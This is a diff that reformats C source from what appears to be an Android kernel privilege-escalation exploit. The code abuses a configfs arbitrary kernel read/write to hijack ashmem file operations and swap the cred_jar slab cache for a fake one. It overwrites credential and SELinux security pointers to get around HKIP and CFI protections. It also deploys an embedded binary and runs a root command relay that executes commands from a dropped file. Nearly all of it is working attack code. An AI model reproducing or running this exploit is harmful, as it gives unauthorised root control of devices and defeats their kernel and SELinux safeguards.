@@ -60,9 +60,8 @@ int repair_fake_fops_llseek(int fd) {
   errno = 0;
   ssize_t rd = configfs_read_once(fd, slot, &after, sizeof(after));
   int rd_errno = errno;
-  int ok = wr == (ssize_t)sizeof(llseek) &&
-           rd == (ssize_t)sizeof(after) &&
-           after == llseek;
+  int ok =
+      wr == (ssize_t)sizeof(llseek) && rd == (ssize_t)sizeof(after) && after == llseek;
   pr_info("cfi repair llseek ok=%d wr=%zd(%d) rd=%zd(%d) after=%016llx "
           "want=%016llx\n",
           ok, wr, wr_errno, rd, rd_errno, (unsigned long long)after,
@@ -85,28 +84,23 @@ int restore_slide_boot_id(int fd) {
     return 1;
   }
   pr_info("bootid: read %016zx\n", boot_id_data);
-  ssize_t r0 = configfs_read_once(
-      fd, boot_id_data, &slide_bootid_before, sizeof(slide_bootid_before));
+  ssize_t r0 = configfs_read_once(fd, boot_id_data, &slide_bootid_before,
+                                  sizeof(slide_bootid_before));
   pr_info("bootid: read ret=%zd before=%016llx errno=%d\n", r0,
           (unsigned long long)slide_bootid_before, errno);
   pr_info("bootid: write %016zx <- %016llx\n", boot_id_data,
           (unsigned long long)slide_bootid_want);
-  slide_bootid_restore_ret =
-    configfs_write_once(
-        fd, boot_id_data, &slide_bootid_want, sizeof(slide_bootid_want));
-  pr_info("bootid: write ret=%zd errno=%d\n", slide_bootid_restore_ret,
-          errno);
-  configfs_read_once(
-      fd, boot_id_data, &slide_bootid_after, sizeof(slide_bootid_after));
+  slide_bootid_restore_ret = configfs_write_once(fd, boot_id_data, &slide_bootid_want,
+                                                 sizeof(slide_bootid_want));
+  pr_info("bootid: write ret=%zd errno=%d\n", slide_bootid_restore_ret, errno);
+  configfs_read_once(fd, boot_id_data, &slide_bootid_after, sizeof(slide_bootid_after));
   pr_info("slide restore boot_id data pid=%d ret=%zd before=%016llx "
           "want=%016llx after=%016llx errno=%d\n",
-          getpid(), slide_bootid_restore_ret,
-          (unsigned long long)slide_bootid_before,
-          (unsigned long long)slide_bootid_want,
-          (unsigned long long)slide_bootid_after, errno);
-  int boot_id_restored =
-      slide_bootid_restore_ret == (ssize_t)sizeof(slide_bootid_want) &&
-      slide_bootid_after == slide_bootid_want;
+          getpid(), slide_bootid_restore_ret, (unsigned long long)slide_bootid_before,
+          (unsigned long long)slide_bootid_want, (unsigned long long)slide_bootid_after,
+          errno);
+  int boot_id_restored = slide_bootid_restore_ret == (ssize_t)sizeof(slide_bootid_want) &&
+                         slide_bootid_after == slide_bootid_want;
 
 #ifdef SLIDE_RB_PARENT_TYPE_RESTORE
   uintptr_t parent_type = canon_addr(SLIDE_LOGGERS_0_1_IMAGE) + sizeof(uint64_t);
@@ -119,12 +113,9 @@ int restore_slide_boot_id(int fd) {
   configfs_read_once(fd, parent_type, &type_after, sizeof(type_after));
   pr_info("slide restore rb parent type pid=%d ret=%zd before=%016llx "
           "want=%016llx after=%016llx errno=%d\n",
-          getpid(), type_restore_ret,
-          (unsigned long long)type_before,
-          (unsigned long long)type_want,
-          (unsigned long long)type_after, errno);
-  return boot_id_restored &&
-         type_restore_ret == (ssize_t)sizeof(type_want) &&
+          getpid(), type_restore_ret, (unsigned long long)type_before,
+          (unsigned long long)type_want, (unsigned long long)type_after, errno);
+  return boot_id_restored && type_restore_ret == (ssize_t)sizeof(type_want) &&
          type_after == type_want;
 #else
   return boot_id_restored;
@@ -160,11 +151,10 @@ static int gid0_arm_fake_jar(int fd, uint64_t *real_jar_out) {
   unsigned cpu = 0;
   syscall(SYS_getcpu, &cpu, NULL, NULL);
   uint64_t poff = 0;
-  configfs_read_once(fd, canon_addr(PER_CPU_OFFSET) + cpu * 8, &poff,
-                     sizeof(poff));
+  configfs_read_once(fd, canon_addr(PER_CPU_OFFSET) + cpu * 8, &poff, sizeof(poff));
   uint64_t real_jar = 0;
-  if (configfs_read_once(fd, canon_addr(CRED_JAR_SYM), &real_jar,
-                         sizeof(real_jar)) != 8) {
+  if (configfs_read_once(fd, canon_addr(CRED_JAR_SYM), &real_jar, sizeof(real_jar)) !=
+      8) {
     return 0;
   }
   uintptr_t fcache = page_base + 0x2000;
@@ -198,8 +188,8 @@ static int gid0_arm_fake_jar(int fd, uint64_t *real_jar_out) {
   return 1;
 }
 
-static void gid0_finish_fake_jar(int fd, uint64_t real_jar,
-                                 uintptr_t target_sec, uintptr_t fobj) {
+static void gid0_finish_fake_jar(int fd, uint64_t real_jar, uintptr_t target_sec,
+                                 uintptr_t fobj) {
   if (target_sec && (target_sec >> 48) == 0xffffULL) {
     configfs_write_once(fd, fobj + CRED_SECURITY_OFF, &target_sec, sizeof(target_sec));
   }
@@ -208,8 +198,7 @@ static void gid0_finish_fake_jar(int fd, uint64_t real_jar,
 }
 
 static void gid0_dbg(const char *fmt, ...) {
-  int f = open("/dev/.hagisk_dev/gid0.dbg", O_WRONLY | O_CREAT | O_APPEND,
-               0666);
+  int f = open("/dev/.hagisk_dev/gid0.dbg", O_WRONLY | O_CREAT | O_APPEND, 0666);
   if (f < 0) {
     return;
   }
@@ -238,7 +227,7 @@ static void gid0_dbg(const char *fmt, ...) {
 static void hvc3_pi_cleanup(int fd, uintptr_t page_base, int child) {
   if (child <= 0)
     return;
-  struct hvc_rw h = { .fd = fd, .blk = (uintptr_t)~0ULL };
+  struct hvc_rw h = {.fd = fd, .blk = (uintptr_t)~0ULL};
   uintptr_t ft = page_base + 0x2380;
   uintptr_t it = canon_addr(SLIDE_INIT_TASK_IMAGE);
   uintptr_t L = 0;
@@ -365,13 +354,11 @@ int try_cfi_stage(void) {
 
   uintptr_t misc_fops = canon_addr(ASHMEM_MISC_FOPS);
   uint64_t pre_fops = 0;
-  ssize_t pre_rb = configfs_read_once(
-      fd, misc_fops, &pre_fops, sizeof(pre_fops));
+  ssize_t pre_rb = configfs_read_once(fd, misc_fops, &pre_fops, sizeof(pre_fops));
   if (pre_rb != (ssize_t)sizeof(pre_fops) || pre_fops != fake_fops) {
     pr_warning("cfi misc_fops mismatch ret=%zd target=%016zx "
                "read=%016llx want=%016zx errno=%d\n",
-               pre_rb, misc_fops, (unsigned long long)pre_fops,
-               fake_fops, errno);
+               pre_rb, misc_fops, (unsigned long long)pre_fops, fake_fops, errno);
     fops_before = pre_fops;
     not_hijacked = (pre_rb == 0);
     cfi_last_step = 4;
@@ -380,8 +367,7 @@ int try_cfi_stage(void) {
   }
 
   char payload[] = "CFI_FRIENDLY_CONFIGFS_BIN_WRITE_OK";
-  ssize_t n =
-    configfs_write_once(fd, binwrite_target, payload, sizeof(payload));
+  ssize_t n = configfs_write_once(fd, binwrite_target, payload, sizeof(payload));
   cfi_write_ret = n;
   pr_info("cfi write ret=%zd errno=%d\n", n, errno);
   if (n != (ssize_t)sizeof(payload)) {
@@ -408,12 +394,10 @@ int try_cfi_stage(void) {
 
   char readback[sizeof(payload)];
   memset(readback, 0, sizeof(readback));
-  ssize_t r =
-    configfs_read_once(fd, binwrite_target, readback, sizeof(readback));
+  ssize_t r = configfs_read_once(fd, binwrite_target, readback, sizeof(readback));
   cfi_read_ret = r;
   pr_info("cfi read ret=%zd errno=%d\n", r, errno);
-  if (r != (ssize_t)sizeof(readback) ||
-      memcmp(readback, payload, sizeof(payload)) != 0) {
+  if (r != (ssize_t)sizeof(readback) || memcmp(readback, payload, sizeof(payload)) != 0) {
     cfi_last_step = 3;
     cfi_last_errno = errno;
     goto fail;
@@ -422,8 +406,8 @@ int try_cfi_stage(void) {
   uint64_t original_fops = canon_addr(ASHMEM_FOPS);
   pr_info("cfi step: restore misc_fops=%016zx <- %016llx\n", misc_fops,
           (unsigned long long)original_fops);
-  ssize_t restore = configfs_write_once(
-      fd, misc_fops, &original_fops, sizeof(original_fops));
+  ssize_t restore =
+      configfs_write_once(fd, misc_fops, &original_fops, sizeof(original_fops));
   pr_info("cfi step: restore done ret=%zd errno=%d\n", restore, errno);
   cfi_restore_ret = restore;
   if (restore != (ssize_t)sizeof(original_fops)) {
@@ -470,12 +454,14 @@ int try_cfi_stage(void) {
     uint64_t tasks_ptrs[2] = {0, 0};
     configfs_read_once(fd, it + TS_TASKS_OFF, tasks_ptrs, sizeof(tasks_ptrs));
 
-    pr_success("[ADB_VERIFY] init_task @ %016zx: comm=\"%s\" pid=%u tgid=%u\n",
-               it, comm, pid_tgid[0], pid_tgid[1]);
-    pr_success("[ADB_VERIFY] real_cred=%016llx cred=%016llx (expected init_cred=%016zx)\n",
-               (unsigned long long)creds[0], (unsigned long long)creds[1],
-               canon_addr(INIT_CRED));
-    pr_success("[ADB_VERIFY] tasks.next=%016llx tasks.prev=%016llx (self_init_task+0x538=%016zx)\n",
+    pr_success("[ADB_VERIFY] init_task @ %016zx: comm=\"%s\" pid=%u tgid=%u\n", it, comm,
+               pid_tgid[0], pid_tgid[1]);
+    pr_success(
+        "[ADB_VERIFY] real_cred=%016llx cred=%016llx (expected init_cred=%016zx)\n",
+        (unsigned long long)creds[0], (unsigned long long)creds[1],
+        canon_addr(INIT_CRED));
+    pr_success("[ADB_VERIFY] tasks.next=%016llx tasks.prev=%016llx "
+               "(self_init_task+0x538=%016zx)\n",
                (unsigned long long)tasks_ptrs[0], (unsigned long long)tasks_ptrs[1],
                it + TS_TASKS_OFF);
   }
@@ -501,14 +487,12 @@ int try_cfi_stage(void) {
     configfs_read_once(fd, cj, &jar, 8);
     pr_success("[DIAG] usercopy_fallback=%u panic_on_warn=%u "
                "memstart=%016llx vabits=%llu cred_jar=%016llx\n",
-               fb_v, pw_v,
-               (unsigned long long)ms_v, (unsigned long long)vb_v,
+               fb_v, pw_v, (unsigned long long)ms_v, (unsigned long long)vb_v,
                (unsigned long long)jar);
     uint64_t poff[8] = {0};
     configfs_read_once(fd, pc, poff, sizeof(poff));
     for (int i = 0; i < 8; i++)
-      pr_success("[DIAG] per_cpu_offset[%d]=%016llx\n", i,
-                 (unsigned long long)poff[i]);
+      pr_success("[DIAG] per_cpu_offset[%d]=%016llx\n", i, (unsigned long long)poff[i]);
     /* DIAG_PIPE (pipe-write whitelist / per-CPU freelist) was tried and
      * REMOVED: establishing pipe phys-r/w requires reading struct page /
      * vmemmap through configfs, which faults on WLZ.  Not viable here. */
@@ -587,8 +571,7 @@ int try_cfi_stage(void) {
     };
     struct sid_probe_shm *pshm = NULL;
     if (svc_mode) {
-      pshm = mmap(NULL, 16384, PROT_READ | PROT_WRITE,
-                  MAP_SHARED | MAP_ANONYMOUS, -1, 0);
+      pshm = mmap(NULL, 16384, PROT_READ | PROT_WRITE, MAP_SHARED | MAP_ANONYMOUS, -1, 0);
       if (pshm == MAP_FAILED) {
         pshm = NULL;
       } else {
@@ -628,17 +611,16 @@ int try_cfi_stage(void) {
       syscall(SYS_getcpu, &c0, NULL, NULL);
 
       uint64_t poff = 0;
-      configfs_read_once(fd, canon_addr(PER_CPU_OFFSET) + c0 * 8, &poff,
-                         sizeof(poff));
+      configfs_read_once(fd, canon_addr(PER_CPU_OFFSET) + c0 * 8, &poff, sizeof(poff));
       uint64_t real_jar = 0;
-      ssize_t jr = configfs_read_once(fd, canon_addr(CRED_JAR_SYM), &real_jar,
-                                      sizeof(real_jar));
+      ssize_t jr =
+          configfs_read_once(fd, canon_addr(CRED_JAR_SYM), &real_jar, sizeof(real_jar));
       uintptr_t fcache = page_base + 0x2000;
       uintptr_t fcpu = page_base + 0x2100;
       uintptr_t fobj = page_base + 0x2200;
       pr_info("fk3: worker=%d poff=%016llx real_jar=%016llx jr=%zd fobj=%016zx\n",
-              (int)getpid(), (unsigned long long)poff,
-              (unsigned long long)real_jar, jr, fobj);
+              (int)getpid(), (unsigned long long)poff, (unsigned long long)real_jar, jr,
+              fobj);
       fsync(1);
 
       long ur = -1;
@@ -667,15 +649,15 @@ int try_cfi_stage(void) {
          * A foreign thread allocating a cred (hwid.core) inside this window
          * walks the fake cpu_slab from another CPU -> freelist poison ->
          * kmem_cache_alloc Oops.  Keep the window minimal. */
-        ssize_t sw = configfs_write_once(fd, canon_addr(CRED_JAR_SYM),
-                                         &fake_jar, sizeof(fake_jar));
+        ssize_t sw = configfs_write_once(fd, canon_addr(CRED_JAR_SYM), &fake_jar,
+                                         sizeof(fake_jar));
         errno = 0;
         ur = syscall(SYS_unshare, 0x10000000 /* CLONE_NEWUSER */);
         ue = errno;
-        configfs_write_once(fd, canon_addr(CRED_JAR_SYM), &real_jar,
-                            sizeof(real_jar));
+        configfs_write_once(fd, canon_addr(CRED_JAR_SYM), &real_jar, sizeof(real_jar));
         pr_info("fk3: fake jar swap=%zd unshare=%ld errno=%d uid=%u "
-                "(real_jar restored)\n", sw, ur, ue, getuid());
+                "(real_jar restored)\n",
+                sw, ur, ue, getuid());
         fsync(1);
       }
 
@@ -700,8 +682,7 @@ int try_cfi_stage(void) {
         }
         /* Fork the shell-SID relay first so the unprivileged channel survives
          * whatever the gid probe below does. */
-        pr_info("fk3: worker go uid=%u gid=%u, forking relay\n", getuid(),
-                getgid());
+        pr_info("fk3: worker go uid=%u gid=%u, forking relay\n", getuid(), getgid());
         fsync(1);
         {
           /* Real gid-0 root through the *legitimate* HKIP update path.
@@ -878,16 +859,15 @@ int try_cfi_stage(void) {
               if (hfd >= 0) {
                 size_t hoff = 0;
                 while (hoff < hu_sz) {
-                  ssize_t hw =
-                      write(hfd, embedded_hu_start + hoff, hu_sz - hoff);
-                  if (hw <= 0) break;
+                  ssize_t hw = write(hfd, embedded_hu_start + hoff, hu_sz - hoff);
+                  if (hw <= 0)
+                    break;
                   hoff += (size_t)hw;
                 }
                 fchmod(hfd, 0755);
                 close(hfd);
                 struct stat st;
-                if (stat("/dev/.hagisk_dev/hu", &st) == 0 &&
-                    st.st_size == (off_t)hu_sz) {
+                if (stat("/dev/.hagisk_dev/hu", &st) == 0 && st.st_size == (off_t)hu_sz) {
                   hu_ok = 1;
                 }
               }
@@ -896,11 +876,10 @@ int try_cfi_stage(void) {
               break;
             usleep(100000);
           }
-          pr_info("rootsvc: hu deploy ok=%d size=%zu cgroup_root=%d\n", hu_ok,
-                  hu_sz, cg_ok);
+          pr_info("rootsvc: hu deploy ok=%d size=%zu cgroup_root=%d\n", hu_ok, hu_sz,
+                  cg_ok);
           if (!no_file_chan) {
-            int mk = open("/dev/.hagisk_dev/su.cmd",
-                          O_WRONLY | O_CREAT, 0666);
+            int mk = open("/dev/.hagisk_dev/su.cmd", O_WRONLY | O_CREAT, 0666);
             if (mk >= 0) {
               fchmod(mk, 0666);
               close(mk);
@@ -910,7 +889,7 @@ int try_cfi_stage(void) {
           uint32_t bdone = 0;
           uint32_t rdone = 0;
           int bfd = -1;
-          struct relay_tty rt = { -1, -1, -1, 0, 0, 0, 0, 0 };
+          struct relay_tty rt = {-1, -1, -1, 0, 0, 0, 0, 0};
           if (no_file_chan) {
             /* Touch /system/bin/sh once: erofs defers the security xattr until
              * the inode is first resolved, and only then does the kernel insert
@@ -927,22 +906,21 @@ int try_cfi_stage(void) {
             dup2(nd, 0);
             dup2(nd, 1);
             dup2(nd, 2);
-            if (nd > 2) close(nd);
+            if (nd > 2)
+              close(nd);
           }
           int srv_sock = hu_sock_init();
           for (;;) {
-            while (waitpid(-1, NULL, WNOHANG) > 0) {}
+            while (waitpid(-1, NULL, WNOHANG) > 0) {
+            }
             hu_sock_pump(srv_sock);
             tty_pump(&rt);
-            relay_blob_service((struct relay_blob_shm *)&pshm->blob_req,
-                               &bdone, &bfd);
-            relay_run_service((struct relay_blob_shm *)&pshm->blob_req,
-                              &rdone);
+            relay_blob_service((struct relay_blob_shm *)&pshm->blob_req, &bdone, &bfd);
+            relay_run_service((struct relay_blob_shm *)&pshm->blob_req, &rdone);
             /* no_file_chan mode: the socket IS the channel; opening the
              * shell_data_file every 20 ms once perm_ok=1 was 50 f2fs walks/s
              * of pure background load (relay stime 26 s, ~7% of a core). */
-            int cf_fd = no_file_chan ? -1
-                                    : open("/dev/.hagisk_dev/su.cmd", O_RDONLY);
+            int cf_fd = no_file_chan ? -1 : open("/dev/.hagisk_dev/su.cmd", O_RDONLY);
             if (cf_fd >= 0) {
               char buf[4096];
               ssize_t rn = read(cf_fd, buf, sizeof(buf) - 1);
@@ -980,27 +958,25 @@ int try_cfi_stage(void) {
                             /* keep servicing file-bridge requests: the worker
                              * may block waiting for a chunk while we wait for
                              * this command's output. */
-                            relay_blob_service(
-                                (struct relay_blob_shm *)&pshm->blob_req,
-                                &bdone, &bfd);
-                            relay_run_service(
-                                (struct relay_blob_shm *)&pshm->blob_req,
-                                &rdone);
+                            relay_blob_service((struct relay_blob_shm *)&pshm->blob_req,
+                                               &bdone, &bfd);
+                            relay_run_service((struct relay_blob_shm *)&pshm->blob_req,
+                                              &rdone);
                             usleep(2000);
                           }
                           int ofd = open("/dev/.hagisk_dev/su.out",
                                          O_WRONLY | O_CREAT | O_APPEND, 0666);
                           if (ofd >= 0) {
                             char hdr[600];
-                            int hn = snprintf(hdr, sizeof(hdr), "## %s\n",
-                                              (char *)pshm->cmd);
+                            int hn =
+                                snprintf(hdr, sizeof(hdr), "## %s\n", (char *)pshm->cmd);
                             if (hn > 0) {
                               ssize_t w1 = write(ofd, hdr, hn);
                               (void)w1;
                             }
                             if (pshm->out_len) {
-                              ssize_t w2 = write(ofd, (const void *)pshm->out,
-                                                 pshm->out_len);
+                              ssize_t w2 =
+                                  write(ofd, (const void *)pshm->out, pshm->out_len);
                               (void)w2;
                             }
                             char ftr[64];
@@ -1022,7 +998,7 @@ int try_cfi_stage(void) {
               }
             }
             if (no_file_chan && !rt.active && srv_sock >= 0) {
-              struct pollfd pfd = { .fd = srv_sock, .events = POLLIN, .revents = 0 };
+              struct pollfd pfd = {.fd = srv_sock, .events = POLLIN, .revents = 0};
               poll(&pfd, 1, 500);
             } else {
               usleep(20000);
@@ -1033,8 +1009,7 @@ int try_cfi_stage(void) {
          * then serve commands. */
         while (!pshm->svc_go)
           usleep(1000);
-        pr_info("rootsvc: worker live sid_go uid=%u euid=%u\n", getuid(),
-                geteuid());
+        pr_info("rootsvc: worker live sid_go uid=%u euid=%u\n", getuid(), geteuid());
         fsync(1);
         uint32_t lastc = 0;
         for (;;) {
@@ -1049,28 +1024,34 @@ int try_cfi_stage(void) {
             /* Shell metacharacters must go to /system/bin/sh -c; the native
              * fast paths only handle a plain "verb arg" line. */
             int plain = strpbrk(cmd, "|&;<>") == NULL;
-            if (plain && strncmp(cmd, "ls", 2) == 0 &&
-                (cmd[2] == 0 || cmd[2] == ' ')) {
+            if (plain && strncmp(cmd, "ls", 2) == 0 && (cmd[2] == 0 || cmd[2] == ' ')) {
               char *p = cmd + 2;
               int long_fmt = 0;
               int show_all = 0;
               int dir_only = 0;
               char *arg = "/";
               while (*p) {
-                while (*p == ' ') p++;
-                if (!*p) break;
+                while (*p == ' ')
+                  p++;
+                if (!*p)
+                  break;
                 if (*p == '-') {
                   p++;
                   while (*p && *p != ' ') {
-                    if (*p == 'l') long_fmt = 1;
-                    if (*p == 'a') show_all = 1;
-                    if (*p == 'd') dir_only = 1;
+                    if (*p == 'l')
+                      long_fmt = 1;
+                    if (*p == 'a')
+                      show_all = 1;
+                    if (*p == 'd')
+                      dir_only = 1;
                     p++;
                   }
                 } else {
                   arg = p;
-                  while (*p && *p != ' ') p++;
-                  if (*p) *p++ = 0;
+                  while (*p && *p != ' ')
+                    p++;
+                  if (*p)
+                    *p++ = 0;
                   break;
                 }
               }
@@ -1083,8 +1064,10 @@ int try_cfi_stage(void) {
                 char *slash = strrchr(arg, '/');
                 if (slash) {
                   size_t dlen = (size_t)(slash - arg);
-                  if (dlen == 0) dlen = 1;
-                  if (dlen >= sizeof(dir_path)) dlen = sizeof(dir_path) - 1;
+                  if (dlen == 0)
+                    dlen = 1;
+                  if (dlen >= sizeof(dir_path))
+                    dlen = sizeof(dir_path) - 1;
                   strncpy(dir_path, arg, dlen);
                   dir_path[dlen] = 0;
                   strncpy(pat, slash + 1, sizeof(pat) - 1);
@@ -1099,14 +1082,15 @@ int try_cfi_stage(void) {
               }
 
               struct stat direct_st;
-              if (!wild && !dir_only && stat(arg, &direct_st) == 0 && !S_ISDIR(direct_st.st_mode)) {
+              if (!wild && !dir_only && stat(arg, &direct_st) == 0 &&
+                  !S_ISDIR(direct_st.st_mode)) {
                 char line[512];
                 char type_c = S_ISLNK(direct_st.st_mode) ? 'l' : '-';
                 int ll = 0;
                 if (long_fmt) {
-                  ll = snprintf(line, sizeof(line), "%c%04o %4u %4u %8llu %s\n",
-                                type_c, direct_st.st_mode & 0777,
-                                (unsigned)direct_st.st_uid, (unsigned)direct_st.st_gid,
+                  ll = snprintf(line, sizeof(line), "%c%04o %4u %4u %8llu %s\n", type_c,
+                                direct_st.st_mode & 0777, (unsigned)direct_st.st_uid,
+                                (unsigned)direct_st.st_gid,
                                 (unsigned long long)direct_st.st_size, arg);
                 } else {
                   ll = snprintf(line, sizeof(line), "%s\n", arg);
@@ -1127,10 +1111,8 @@ int try_cfi_stage(void) {
                 if (stat(arg, &st) == 0) {
                   char m[256];
                   int ml = snprintf(m, sizeof(m), "%c%04o %u %u %llu %s\n",
-                                    S_ISDIR(st.st_mode) ? 'd' : '-',
-                                    st.st_mode & 0777,
-                                    (unsigned)st.st_uid,
-                                    (unsigned)st.st_gid,
+                                    S_ISDIR(st.st_mode) ? 'd' : '-', st.st_mode & 0777,
+                                    (unsigned)st.st_uid, (unsigned)st.st_gid,
                                     (unsigned long long)st.st_size, arg);
                   if (ml > 0 && ml < 2000) {
                     memcpy((void *)pshm->out, m, (size_t)ml);
@@ -1148,8 +1130,10 @@ int try_cfi_stage(void) {
                 DIR *dp = NULL;
                 for (int att = 0; att < 10; att++) {
                   dp = opendir(arg);
-                  if (dp) break;
-                  if (errno != EACCES && errno != EPERM) break;
+                  if (dp)
+                    break;
+                  if (errno != EACCES && errno != EPERM)
+                    break;
                   usleep(60000); /* the AVC patcher grants it, then retry */
                 }
                 if (!dp) {
@@ -1175,10 +1159,11 @@ int try_cfi_stage(void) {
                       struct stat st;
                       if (fstatat(dfd, de->d_name, &st, AT_SYMLINK_NOFOLLOW) == 0) {
                         char line[512];
-                        char type_c = S_ISDIR(st.st_mode) ? 'd' : (S_ISLNK(st.st_mode) ? 'l' : '-');
+                        char type_c =
+                            S_ISDIR(st.st_mode) ? 'd' : (S_ISLNK(st.st_mode) ? 'l' : '-');
                         int ll = snprintf(line, sizeof(line), "%c%04o %4u %4u %8llu %s\n",
-                                          type_c, st.st_mode & 0777,
-                                          (unsigned)st.st_uid, (unsigned)st.st_gid,
+                                          type_c, st.st_mode & 0777, (unsigned)st.st_uid,
+                                          (unsigned)st.st_gid,
                                           (unsigned long long)st.st_size, de->d_name);
                         if (ll > 0 && total + (size_t)ll < 2000) {
                           memcpy((void *)((char *)pshm->out + total), line, (size_t)ll);
@@ -1202,12 +1187,14 @@ int try_cfi_stage(void) {
               pshm->out_len = total;
               pshm->out_done = lastc;
               native_done = 1;
-            } else if (plain && (strcmp(cmd, "dmesg") == 0 || strncmp(cmd, "dmesg ", 6) == 0)) {
+            } else if (plain &&
+                       (strcmp(cmd, "dmesg") == 0 || strncmp(cmd, "dmesg ", 6) == 0)) {
               extern int klogctl(int type, char *bufp, int len);
               int r = klogctl(3, (char *)pshm->out, 1999);
               if (r < 0) {
                 char m[128];
-                int ml = snprintf(m, sizeof(m), "dmesg: klogctl failed: %s\n", strerror(errno));
+                int ml = snprintf(m, sizeof(m), "dmesg: klogctl failed: %s\n",
+                                  strerror(errno));
                 if (ml > 0 && ml < 2000) {
                   memcpy((void *)pshm->out, m, (size_t)ml);
                   pshm->out_len = (uint32_t)ml;
@@ -1233,7 +1220,7 @@ int try_cfi_stage(void) {
                 if (errno != EACCES && errno != EPERM) {
                   break;
                 }
-                usleep(60000);   /* the AVC patcher grants it, then retry */
+                usleep(60000); /* the AVC patcher grants it, then retry */
               }
               uint32_t total = 0;
               if (fd2 < 0) {
@@ -1258,11 +1245,14 @@ int try_cfi_stage(void) {
               native_done = 1;
             } else if (plain && strncmp(cmd, "rm ", 3) == 0) {
               char *arg = cmd + 3;
-              while (*arg == ' ') arg++;
+              while (*arg == ' ')
+                arg++;
               while (*arg == '-') {
                 arg++;
-                while (*arg && *arg != ' ') arg++;
-                while (*arg == ' ') arg++;
+                while (*arg && *arg != ' ')
+                  arg++;
+                while (*arg == ' ')
+                  arg++;
               }
               char m[256];
               int ml = 0;
@@ -1273,7 +1263,8 @@ int try_cfi_stage(void) {
                 ml = snprintf(m, sizeof(m), "rm: %s failed: %s\n", arg, strerror(errno));
                 pshm->exit_status = 1;
               }
-              if (ml > 2000) ml = 2000;
+              if (ml > 2000)
+                ml = 2000;
               memcpy((void *)pshm->out, m, (size_t)ml);
               pshm->out_len = (uint32_t)ml;
               pshm->out_done = lastc;
@@ -1313,8 +1304,7 @@ int try_cfi_stage(void) {
               if (bs == 0 || bs > sizeof(ddbuf)) {
                 bs = sizeof(ddbuf);
               }
-              unsigned long long limit =
-                  cnts ? strtoull(cnts, NULL, 0) : 0;
+              unsigned long long limit = cnts ? strtoull(cnts, NULL, 0) : 0;
               int sfd = -1, dfd = -1;
               for (int att = 0; att < 12 && ifs; att++) {
                 sfd = open(ifs, O_RDONLY);
@@ -1346,7 +1336,7 @@ int try_cfi_stage(void) {
                 derr = errno;
               } else if (dfd < 0) {
                 if (dst_errno == EACCES || dst_errno == EPERM) {
-                  bridge = 1;   /* dest label writable only by the relay */
+                  bridge = 1; /* dest label writable only by the relay */
                 } else {
                   derr = dst_errno;
                 }
@@ -1467,10 +1457,9 @@ int try_cfi_stage(void) {
                 close(dfd);
               }
               char m[160];
-              int ml = derr
-                           ? snprintf(m, sizeof(m), "dd: error %d after %llu\n",
-                                      derr, done)
-                           : snprintf(m, sizeof(m), "dd: %llu bytes\n", done);
+              int ml =
+                  derr ? snprintf(m, sizeof(m), "dd: error %d after %llu\n", derr, done)
+                       : snprintf(m, sizeof(m), "dd: %llu bytes\n", done);
               if (ml > 0) {
                 if (ml > 2000) {
                   ml = 2000;
@@ -1481,23 +1470,20 @@ int try_cfi_stage(void) {
               pshm->exit_status = derr ? 1 : 0;
               pshm->out_done = lastc;
               native_done = 1;
-            } else if (strncmp(cmd, "klog", 4) == 0 &&
-                       (cmd[4] == 0 || cmd[4] == ' ')) {
+            } else if (strncmp(cmd, "klog", 4) == 0 && (cmd[4] == 0 || cmd[4] == ' ')) {
               /* Tail of the kernel ring buffer; only the init domain holds
                * CAP_SYSLOG, so this is the one way to see HKIP oopses.
                * Prefer the last BUG/oops block over the very tail. */
               static char kb[1 << 20];
-              int n = (int)syscall(116 /* SYS_syslog */, 3, kb,
-                                   (int)sizeof(kb));
+              int n = (int)syscall(116 /* SYS_syslog */, 3, kb, (int)sizeof(kb));
               const char *src = kb;
               int len = n;
               if (n > 0) {
-                const char *keys[] = {"kernel BUG at", "Internal error",
-                                      "Unable to handle", "hkip_set_bit",
-                                      "HKIP", "BUG:"};
+                const char *keys[] = {
+                    "kernel BUG at", "Internal error", "Unable to handle",
+                    "hkip_set_bit",  "HKIP",           "BUG:"};
                 const char *best = NULL;
-                for (unsigned k = 0;
-                     k < sizeof(keys) / sizeof(keys[0]) && !best; k++) {
+                for (unsigned k = 0; k < sizeof(keys) / sizeof(keys[0]) && !best; k++) {
                   const char *p = kb;
                   int kl = (int)strlen(keys[k]);
                   while ((p = strstr(p, keys[k])) != NULL) {
@@ -1540,8 +1526,8 @@ int try_cfi_stage(void) {
               native_done = 1;
             } else if (strcmp(cmd, "id") == 0) {
               char m[128];
-              int ml = snprintf(m, sizeof(m), "uid=%u gid=%u euid=%u egid=%u\n",
-                                getuid(), getgid(), geteuid(), getegid());
+              int ml = snprintf(m, sizeof(m), "uid=%u gid=%u euid=%u egid=%u\n", getuid(),
+                                getgid(), geteuid(), getegid());
               if (ml > 0) {
                 if (ml > 2000) {
                   ml = 2000;
@@ -1552,11 +1538,10 @@ int try_cfi_stage(void) {
               pshm->exit_status = 0;
               pshm->out_done = lastc;
               native_done = 1;
-            } else if (strcmp(cmd, "attr") == 0 ||
-                       strcmp(cmd, "ctx") == 0) {
+            } else if (strcmp(cmd, "attr") == 0 || strcmp(cmd, "ctx") == 0) {
               char m[128];
-              int ml = snprintf(m, sizeof(m), "uid=%u euid=%u gid=%u attr=",
-                                getuid(), geteuid(), getgid());
+              int ml = snprintf(m, sizeof(m), "uid=%u euid=%u gid=%u attr=", getuid(),
+                                geteuid(), getgid());
               int fd2 = open("/proc/self/attr/current", O_RDONLY);
               if (fd2 >= 0 && ml > 0 && ml < 100) {
                 ssize_t rr = read(fd2, m + ml, sizeof(m) - (size_t)ml - 1);
@@ -1606,12 +1591,11 @@ int try_cfi_stage(void) {
                   total = 2000;
                 }
                 if (total) {
-                  memcpy((void *)pshm->out, (const void *)pshm->run_out,
-                         total);
+                  memcpy((void *)pshm->out, (const void *)pshm->run_out, total);
                 }
                 pshm->exit_status = pshm->run_rc;
               } else {
-                pshm->exit_status = 124;   /* timeout */
+                pshm->exit_status = 124; /* timeout */
               }
               pshm->out_len = total;
               pshm->out_done = lastc;
@@ -1626,8 +1610,7 @@ int try_cfi_stage(void) {
         (void)gr;
         close(pg[0]);
       }
-      pr_info("fk3: worker awake go=%c uid=%u euid=%u\n", go, getuid(),
-              geteuid());
+      pr_info("fk3: worker awake go=%c uid=%u euid=%u\n", go, getuid(), geteuid());
       fsync(1);
       if (go == 'G') {
         /* execve keeps the same task/pid, so the HKIP bit enrolled by the
@@ -1681,9 +1664,8 @@ int try_cfi_stage(void) {
       rr_ret = read(pw[0], &rr, sizeof(rr));
       close(pw[0]);
     }
-    pr_info("fk3: parent_fork=%d(%d) ready=%zd pid=%d unshare=%d(%d)\n",
